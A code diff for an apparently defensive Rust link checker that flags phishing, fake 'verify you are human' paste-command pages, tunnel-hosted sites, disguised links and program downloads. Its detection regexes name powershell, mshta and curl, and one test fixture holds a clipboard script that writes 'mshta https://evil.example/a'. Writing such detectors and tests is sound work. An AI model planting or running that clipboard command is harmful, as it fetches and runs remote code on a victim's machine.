@@ -6,7 +6,7 @@ use std::time::Duration;
 use chrono::{DateTime, Utc};
 use regex::Regex;
 use reqwest::dns::{Addrs, Name, Resolve, Resolving};
-use reqwest::header::{ACCEPT, CONTENT_TYPE, LOCATION};
+use reqwest::header::{ACCEPT, CONTENT_DISPOSITION, CONTENT_TYPE, LOCATION};
 use reqwest::{Client, Url, redirect};
 use serde_json::Value;
 use tokio::sync::OnceCell;
@@ -131,6 +131,25 @@ static SITE_NAME: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(r#"(?is)<meta[^>]*property=["']og:site_name["'][^>]*content=["']([^"']*)|<meta[^>]*content=["']([^"']*)["'][^>]*property=["']og:site_name"#)
         .expect("valid regex")
 });
+static SCRIPT: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"(?is)<script\b.*?</script>|<style\b.*?</style>").expect("valid regex")
+});
+static ROBOT_CHECK: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"(?i)\brobot\b|\bhuman\b|captcha|រ៉ូបូត|មនុស្សយន្ត|មនុស្សពិត").expect("valid regex")
+});
+static PASTE_KEYS: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(
+        r"(?i)\bwin(?:dows)?(?: key| button)? ?\+ ?r\b.{0,300}(?:ctrl ?\+ ?v\b|\bpaste\b|បិទភ្ជាប់)",
+    )
+    .expect("valid regex")
+});
+static COPIED_COMMAND: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(
+        r"(?is)(?:clipboard\.writeText|execCommand).{0,2000}\b(?:powershell|pwsh|mshta|curl|osascript|cmd(?:\.exe)? /c)\b|\b(?:powershell|pwsh|mshta|osascript)\b.{0,2000}(?:clipboard\.writeText|execCommand)",
+    )
+    .expect("valid regex")
+});
+static TAG: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"<[^>]*>").expect("valid regex"));
 static PASSWORD_INPUT: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(r#"(?i)<input[^>]*type\s*=\s*["']?password"#).expect("valid regex")
 });
@@ -156,15 +175,60 @@ struct Page {
     title: Option<String>,
     site_name: Option<String>,
     asks_password: bool,
+    tells_to_paste: bool,
     /// What the link downloads, when it's a program rather than a page.
     program: Option<FileKind>,
 }
 
 /// Programs people get tricked into downloading; `.com` and `.js` are left out because ordinary paths end in them.
 const PROGRAM_EXTENSIONS: &[&str] = &[
-    "apk", "xapk", "apks", "exe", "scr", "msi", "bat", "cmd", "vbs", "ps1", "hta", "jar", "dmg",
-    "iso", "lnk",
+    "apk",
+    "xapk",
+    "apks",
+    "exe",
+    "scr",
+    "msi",
+    "bat",
+    "cmd",
+    "vbs",
+    "ps1",
+    "hta",
+    "jar",
+    "dmg",
+    "iso",
+    "lnk",
+    "apkm",
+    "msix",
+    "appinstaller",
+    "vbe",
+    "wsf",
+    "chm",
+    "jnlp",
+    "pyzw",
+    "vhd",
+    "vhdx",
+    "rdp",
+    "mobileconfig",
 ];
+
+/// Services that put a page running on someone's own computer online for a while.
+const TUNNELS: &[&str] = &[
+    "trycloudflare.com",
+    "ngrok.io",
+    "ngrok.app",
+    "ngrok.dev",
+    "ngrok-free.app",
+    "ngrok-free.dev",
+    "loca.lt",
+    "serveo.net",
+    "lhr.life",
+    "localhost.run",
+    "devtunnels.ms",
+];
+
+static DOWNLOAD_NAME: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"(?i)filename\*?\s*=\s*(?:utf-8'[^']*')?"?([^";]+)"#).expect("valid regex")
+});
 
 pub struct LinkChecker {
     http: Client,
@@ -205,31 +269,33 @@ impl LinkChecker {
     }
 
     /// For links found inside files: nothing is opened, so one-time links in private documents aren't used up.
-    pub async fn check_without_visiting(&self, mut url: Url) -> Check {
-        // Queries in private documents can hold tokens, and lookups work on the host and path.
-        url.set_query(None);
-        url.set_fragment(None);
-        let _ = url.set_username("");
-        let _ = url.set_password(None);
+    pub async fn check_without_visiting(&self, url: Url) -> Check {
         self.check_url(url, false).await
     }
 
     async fn check_url(&self, url: Url, visit: bool) -> Check {
         let start = Instant::now();
-        let chain = if visit {
-            self.follow_redirects(url, start + REDIRECT_BUDGET).await
-        } else {
-            vec![url]
+        let mut chain = match destination(&url) {
+            Some(end) => vec![url, end],
+            None => vec![url],
         };
+        if visit && let Some(end) = chain.pop() {
+            chain.extend(self.follow_redirects(end, start + REDIRECT_BUDGET).await);
+        }
+        // Queries in private documents can hold tokens, and lookups work on the host and path.
+        let mut sent = chain.clone();
+        if !visit {
+            sent.iter_mut().for_each(strip_private);
+        }
         let first = &chain[0];
         let last = &chain[chain.len() - 1];
 
         let mut signals = Vec::new();
-        for signal in chain
+        let named = chain
             .iter()
             .filter_map(Url::domain)
-            .flat_map(lookalike_signals)
-        {
+            .flat_map(lookalike_signals);
+        for signal in chain.iter().flat_map(url_signals).chain(named) {
             if !signals.contains(&signal) {
                 signals.push(signal);
             }
@@ -258,7 +324,7 @@ impl LinkChecker {
             },
             async {
                 let safe_browsing = self.safe_browsing.as_ref()?;
-                match timeout_at(deadline, safe_browsing.lookup(&chain)).await {
+                match timeout_at(deadline, safe_browsing.lookup(&sent)).await {
                     Ok(Ok(threat)) => threat,
                     Ok(Err(error)) => {
                         tracing::warn!(%error, "Safe Browsing lookup failed");
@@ -276,7 +342,7 @@ impl LinkChecker {
                     return None;
                 }
                 let abusech = self.abusech.as_ref()?;
-                match timeout_at(deadline, abusech.known_link(&chain)).await {
+                match timeout_at(deadline, abusech.known_link(&sent)).await {
                     Ok(Ok(listed)) => Some(listed),
                     Ok(Err(error)) => {
                         tracing::warn!(%error, "URLhaus lookup failed");
@@ -334,20 +400,10 @@ impl LinkChecker {
             if !is_fetchable(current) {
                 break;
             }
-            let Ok(Ok(response)) =
-                timeout_at(deadline, self.http.head(current.clone()).send()).await
-            else {
-                break;
-            };
-            if !response.status().is_redirection() {
-                break;
-            }
-            let next = response
-                .headers()
-                .get(LOCATION)
-                .and_then(|location| location.to_str().ok())
-                .and_then(|location| current.join(location).ok())
-                .filter(|next| next.host().is_some());
+            let next = timeout_at(deadline, next_hop(&self.http, current))
+                .await
+                .ok()
+                .flatten();
             match next {
                 Some(next) => chain.push(next),
                 None => break,
@@ -373,12 +429,15 @@ impl LinkChecker {
             .and_then(|value| value.to_str().ok())
             .unwrap_or_default()
             .to_ascii_lowercase();
+        let disposition = response
+            .headers()
+            .get(CONTENT_DISPOSITION)
+            .map(|value| String::from_utf8_lossy(value.as_bytes()).into_owned())
+            .unwrap_or_default();
         if !response.status().is_success() {
             return None;
         }
-        let program =
-            file::kind_from_mime(content_type.split(';').next().unwrap_or_default().trim())
-                .filter(|kind| kind.is_dangerous() && *kind != FileKind::WebPage);
+        let program = downloaded(&content_type, &disposition);
         if program.is_some() {
             return Some(Page {
                 program,
@@ -438,8 +497,18 @@ fn parse_page(html: &str) -> Page {
         title: capture(&TITLE),
         site_name: capture(&SITE_NAME),
         asks_password: PASSWORD_INPUT.is_match(html),
+        tells_to_paste: tells_to_paste(html),
         program: None,
     }
+}
+
+/// The fake "prove you're human" page; tutorials mention the same keys without the robot check.
+fn tells_to_paste(html: &str) -> bool {
+    let visible = SCRIPT.replace_all(html, " ");
+    let visible = TAG.replace_all(&visible, " ").replace("&nbsp;", " ");
+    let visible = visible.split_whitespace().collect::<Vec<_>>().join(" ");
+    ROBOT_CHECK.is_match(&visible)
+        && (PASTE_KEYS.is_match(&visible) || COPIED_COMMAND.is_match(html))
 }
 
 fn clean_text(text: &str) -> String {
@@ -464,12 +533,27 @@ pub fn html_signals(html: &str) -> Vec<Signal> {
 }
 
 fn program_in_path(url: &Url) -> Option<FileKind> {
-    let name = url.path_segments()?.next_back()?;
-    let extension = name.rsplit_once('.')?.1.to_ascii_lowercase();
-    PROGRAM_EXTENSIONS
-        .contains(&extension.as_str())
-        .then(|| file::kind_from_name(name))
-        .flatten()
+    let program = |name: &str| {
+        let extension = name.rsplit_once('.')?.1.to_ascii_lowercase();
+        PROGRAM_EXTENSIONS
+            .contains(&extension.as_str())
+            .then(|| file::kind_from_name(name))
+            .flatten()
+    };
+    let in_path = url
+        .path_segments()
+        .and_then(|parts| parts.rev().find(|part| !part.is_empty()))
+        .and_then(program);
+    in_path.or_else(|| {
+        url.query_pairs()
+            .filter(|(key, _)| {
+                matches!(
+                    key.to_ascii_lowercase().as_str(),
+                    "file" | "filename" | "file_name" | "name" | "download" | "path"
+                )
+            })
+            .find_map(|(_, value)| program(&value))
+    })
 }
 
 fn page_signals(page: &Page, found: &[Signal]) -> Vec<Signal> {
@@ -483,6 +567,9 @@ fn page_signals(page: &Page, found: &[Signal]) -> Vec<Signal> {
     }
     if page.asks_password {
         signals.push(Signal::PasswordPage);
+    }
+    if page.tells_to_paste {
+        signals.push(Signal::PasteCommand);
     }
     signals
 }
@@ -547,12 +634,135 @@ pub fn impersonated_brand(username: &str) -> Option<&'static str> {
         .map(|brand| brand.name)
 }
 
+/// What the address itself gives away, before anything is looked up.
+fn url_signals(url: &Url) -> Vec<Signal> {
+    let mut signals = Vec::new();
+    // Browsers drop what's before the "@", so "ababank.com@evil.example" opens evil.example.
+    if url.username().contains('.') {
+        signals.push(Signal::DisguisedLink);
+    }
+    match url.host() {
+        Some(Host::Ipv4(ip)) if is_public(ip.into()) => signals.push(Signal::BareAddress),
+        Some(Host::Ipv6(ip)) if is_public(ip.into()) => signals.push(Signal::BareAddress),
+        Some(Host::Domain(host)) => {
+            let first = url.path_segments().and_then(|mut parts| parts.next());
+            if TUNNELS.iter().any(|tunnel| {
+                host.strip_suffix(tunnel)
+                    .is_some_and(|rest| rest.ends_with('.'))
+            }) {
+                signals.push(Signal::TemporarySite);
+            } else if matches!(host, "t.me" | "telegram.me")
+                && matches!(first, Some("proxy" | "socks"))
+            {
+                signals.push(Signal::TelegramProxy);
+            }
+        }
+        _ => {}
+    }
+    signals
+}
+
+/// Whether a link's visible text names a different site from the one it opens.
+pub fn shows_other_site(shown: &str, real: &Url) -> bool {
+    let shown = shown.trim();
+    if shown.contains(char::is_whitespace) {
+        return false;
+    }
+    let spelled_out = shown.contains("://") || shown.starts_with("www.");
+    let Some(shown) = parse_http_url(shown).or_else(|| parse_http_url(&format!("http://{shown}")))
+    else {
+        return false;
+    };
+    let (Some(shown), Some(real)) = (shown.domain(), real.host_str()) else {
+        return false;
+    };
+    let (shown_site, real_site) = (sites::identify(shown), sites::identify(real));
+    let same_owner = shown_site
+        .zip(real_site)
+        .is_some_and(|(shown, real)| shown.name == real.name);
+    // "setup.zip" is a file name as often as an address, so a bare name must be a known site.
+    (spelled_out || shown_site.is_some())
+        && !same_owner
+        && psl::domain_str(shown).unwrap_or(shown) != psl::domain_str(real).unwrap_or(real)
+}
+
+/// The program a response downloads, from its type or the file name it gives.
+fn downloaded(content_type: &str, disposition: &str) -> Option<FileKind> {
+    let name = DOWNLOAD_NAME
+        .captures(disposition)
+        .and_then(|captures| file::kind_from_name(captures[1].trim()));
+    file::kind_from_mime(content_type.split(';').next().unwrap_or_default().trim())
+        .into_iter()
+        .chain(name)
+        .find(|&kind| file::is_program(kind))
+}
+
+/// Where a link redirects. Some sites only answer a full request, which banks and logins never get.
+async fn next_hop(http: &Client, url: &Url) -> Option<Url> {
+    let mut response = http.head(url.clone()).send().await.ok()?;
+    let status = response.status();
+    let open = url
+        .host_str()
+        .and_then(sites::identify)
+        .is_none_or(|site| site.kind.has_public_pages() || site.kind == Kind::Shortener);
+    if open && (status.is_client_error() || status.is_server_error()) {
+        response = http.get(url.clone()).send().await.ok()?;
+    }
+    if !response.status().is_redirection() {
+        return None;
+    }
+    let location = response.headers().get(LOCATION)?.to_str().ok()?;
+    url.join(location).ok().filter(|next| next.host().is_some())
+}
+
+fn strip_private(url: &mut Url) {
+    url.set_query(None);
+    url.set_fragment(None);
+    let _ = url.set_username("");
+    let _ = url.set_password(None);
+}
+
+/// Where a big site's "you are leaving" link goes, so its own name doesn't vouch for it.
+fn destination(url: &Url) -> Option<Url> {
+    let host = url.host_str()?;
+    let path = url.path();
+    let google = psl::domain_str(host).is_some_and(|domain| domain.starts_with("google."));
+    if google && let Some(page) = path.strip_prefix("/amp/s/") {
+        return parse_http_url(&format!("https://{page}"));
+    }
+    let keys: &[&str] = match host.strip_prefix("www.").unwrap_or(host) {
+        _ if google && path == "/url" => &["q", "url"],
+        "l.facebook.com" | "lm.facebook.com" | "l.instagram.com" | "l.messenger.com" => &["u"],
+        "youtube.com" | "m.youtube.com" if path == "/redirect" => &["q"],
+        "linkedin.com" if path == "/redir/redirect" || path == "/safety/go" => &["url"],
+        "t.me" if path == "/iv" => &["url"],
+        _ => return None,
+    };
+    url.query_pairs()
+        .filter(|(key, _)| keys.contains(&key.as_ref()))
+        .find_map(|(_, value)| parse_http_url(&value))
+}
+
+/// A link that needs its own check even next to another one from the same site.
+pub fn stands_out(url: &Url) -> bool {
+    program_in_path(url).is_some() || !url_signals(url).is_empty()
+}
+
 fn is_new_domain(age_days: Option<i64>) -> bool {
     age_days.is_some_and(|days| days < NEW_DOMAIN_DAYS)
 }
 
 pub fn parse_http_url(text: &str) -> Option<Url> {
-    Url::parse(text.trim())
+    let text = text.trim();
+    // Telegram's own links for adding a proxy do the same as their t.me form.
+    if let Some(proxy) = text
+        .strip_prefix("tg://")
+        .or_else(|| text.strip_prefix("tg:"))
+        .filter(|link| link.starts_with("proxy?") || link.starts_with("socks?"))
+    {
+        return Url::parse(&format!("https://t.me/{proxy}")).ok();
+    }
+    Url::parse(text)
         .ok()
         .filter(|url| matches!(url.scheme(), "http" | "https") && url.host().is_some())
 }
@@ -751,12 +961,193 @@ mod tests {
             path("https://x.example/setup.EXE?v=2"),
             Some(FileKind::WindowsProgram)
         );
+        assert_eq!(
+            path("https://x.example/TestFlight.mobileconfig"),
+            Some(FileKind::IosProfile)
+        );
+        assert_eq!(
+            path("https://x.example/salary.pyzw"),
+            Some(FileKind::Script)
+        );
+        assert_eq!(
+            path("https://x.example/office.rdp"),
+            Some(FileKind::RemoteDesktop)
+        );
         assert_eq!(path("https://x.example/site.com"), None);
         assert_eq!(path("https://x.example/app.js"), None);
         assert_eq!(path("https://x.example/"), None);
     }
 
     use super::*;
+
+    fn found(url: &str) -> Vec<Signal> {
+        url_signals(&Url::parse(url).unwrap())
+    }
+
+    #[test]
+    fn links_that_hide_where_they_go_are_flagged() {
+        for (url, signal) in [
+            (
+                "https://ababank.com@evil.example/login",
+                Signal::DisguisedLink,
+            ),
+            ("http://45.12.3.4/aba", Signal::BareAddress),
+            ("http://[2606:4700::1111]/", Signal::BareAddress),
+            ("https://blue-cat.trycloudflare.com/", Signal::TemporarySite),
+            ("https://1a2b.ngrok-free.app/login", Signal::TemporarySite),
+            (
+                "https://t.me/proxy?server=1.example&port=443",
+                Signal::TelegramProxy,
+            ),
+            ("https://t.me/socks?server=1.example", Signal::TelegramProxy),
+        ] {
+            assert_eq!(found(url), [signal], "{url}");
+        }
+        for url in [
+            "https://www.ababank.com/",
+            "http://192.168.1.1/",
+            "https://t.me/proxynews",
+            "https://trycloudflare.com/",
+            "https://sokha@example.com/",
+        ] {
+            assert_eq!(found(url), [], "{url}");
+        }
+    }
+
+    #[tokio::test]
+    async fn link_tricks_reach_the_check_without_a_visit() {
+        let url = Url::parse("http://ababank.com@45.12.3.4/login").unwrap();
+        let check = LinkChecker::new()
+            .unwrap()
+            .check_without_visiting(url)
+            .await;
+        assert_eq!(check.signals, [Signal::DisguisedLink, Signal::BareAddress]);
+    }
+
+    #[test]
+    fn a_shown_address_must_match_where_the_link_goes() {
+        let hides = |shown: &str, real: &str| shows_other_site(shown, &Url::parse(real).unwrap());
+        assert!(hides(
+            "https://www.ababank.com/promo",
+            "https://evil.example/x"
+        ));
+        assert!(hides("ababank.com", "https://t.me/somebody"));
+        assert!(!hides("https://ababank.com", "https://www.ababank.com/en"));
+        assert!(!hides("Click here", "https://evil.example/x"));
+        assert!(!hides("setup.zip", "https://github.com/a/b"));
+        assert!(!hides("facebook.com", "https://fb.com/page"));
+    }
+
+    #[test]
+    fn pages_that_tell_you_to_paste_a_command_are_flagged() {
+        let page = "<h1>Verify you are human</h1><li>Press <b>Win</b> + <b>R</b></li>
+            <li>Press <b>Ctrl</b> + <b>V</b></li><li>Press Enter</li>";
+        assert_eq!(html_signals(page), [Signal::PasteCommand]);
+        assert!(html_signals("<p>Press Ctrl + V to paste your text</p>").is_empty());
+    }
+
+    #[test]
+    fn tutorials_about_commands_are_not_flagged() {
+        let filler = "<p>More about the registry.</p>".repeat(20);
+        for page in [
+            format!("<p>Press Windows + R, type regedit.</p>{filler}<p>Paste the key here.</p>"),
+            "<pre>powershell -c \"irm get.scoop.sh | iex\"</pre>".to_owned(),
+            "<p>Press Win+R, then paste the path with Ctrl+V.</p>".to_owned(),
+        ] {
+            assert!(html_signals(&page).is_empty(), "{page}");
+        }
+        let hidden = r#"<p>I'm not a robot</p><script>navigator.clipboard.writeText("mshta https://evil.example/a")</script>"#;
+        assert_eq!(html_signals(hidden), [Signal::PasteCommand]);
+    }
+
+    #[tokio::test]
+    async fn redirect_links_of_big_sites_are_judged_by_where_they_go() {
+        let checker = LinkChecker::new().unwrap();
+        for url in [
+            "https://www.google.com/url?q=https://ababank-verify.top/login&sa=D",
+            "https://l.facebook.com/l.php?u=https%3A%2F%2Fababank-verify.top%2F",
+            "https://www.youtube.com/redirect?q=https%3A%2F%2Fababank-verify.top",
+            "https://www.google.com/amp/s/ababank-verify.top/login",
+        ] {
+            let check = checker
+                .check_without_visiting(Url::parse(url).unwrap())
+                .await;
+            assert_eq!(check.signals, [Signal::Lookalike("ABA")], "{url}");
+            let Subject::Link(link) = check.subject else {
+                panic!()
+            };
+            assert_eq!(link.redirected_to.as_deref(), Some("ababank-verify.top"));
+        }
+        for url in [
+            "https://www.google.com/search?q=https://ababank-verify.top",
+            "https://www.google.com/url?q=https://www.ababank.com/en",
+        ] {
+            let check = checker
+                .check_without_visiting(Url::parse(url).unwrap())
+                .await;
+            assert!(check.signals.is_empty(), "{url}");
+        }
+    }
+
+    #[test]
+    fn programs_are_found_in_queries_and_before_a_last_slash() {
+        let kind = |url: &str| program_in_path(&Url::parse(url).unwrap());
+        for url in [
+            "https://evil.example/dl/ABA.apk/",
+            "https://evil.example/get?file=ABA.apk",
+            "https://evil.example/get?id=1&filename=ABA%20Mobile.apk",
+        ] {
+            assert_eq!(kind(url), Some(FileKind::AndroidApp), "{url}");
+        }
+        assert_eq!(kind("https://example.com/search?q=setup.exe"), None);
+    }
+
+    #[tokio::test]
+    async fn sites_that_refuse_head_still_show_their_redirect() {
+        use tokio::io::{AsyncReadExt, AsyncWriteExt};
+        let server = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let url = Url::parse(&format!("http://{}/", server.local_addr().unwrap())).unwrap();
+        tokio::spawn(async move {
+            while let Ok((mut socket, _)) = server.accept().await {
+                let mut request = [0; 1024];
+                let read = socket.read(&mut request).await.unwrap_or(0);
+                let answer = match request[..read].starts_with(b"HEAD") {
+                    true => "HTTP/1.1 405 No\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
+                    false => {
+                        "HTTP/1.1 302 Found\r\nLocation: https://evil.example/\r\nContent-Length: 0\r\nConnection: close\r\n\r\n"
+                    }
+                };
+                let _ = socket.write_all(answer.as_bytes()).await;
+            }
+        });
+        let http = Client::builder()
+            .redirect(redirect::Policy::none())
+            .no_proxy()
+            .build()
+            .unwrap();
+        let next = next_hop(&http, &url).await;
+        assert_eq!(next.unwrap().as_str(), "https://evil.example/");
+    }
+
+    #[test]
+    fn downloads_are_named_by_their_headers() {
+        let kind = |mime: &str, disposition: &str| downloaded(mime, disposition);
+        let octets = "application/octet-stream";
+        assert_eq!(
+            kind(octets, "attachment; filename=\"ABA Mobile.apk\""),
+            Some(FileKind::AndroidApp)
+        );
+        assert_eq!(
+            kind(octets, "attachment; filename*=UTF-8''salary.exe"),
+            Some(FileKind::WindowsProgram)
+        );
+        assert_eq!(
+            kind("application/vnd.android.package-archive", ""),
+            Some(FileKind::AndroidApp)
+        );
+        assert_eq!(kind("application/pdf", "inline; filename=a.pdf"), None);
+        assert_eq!(kind("text/html", ""), None);
+    }
 
     #[test]
     fn private_and_special_addresses_are_blocked() {
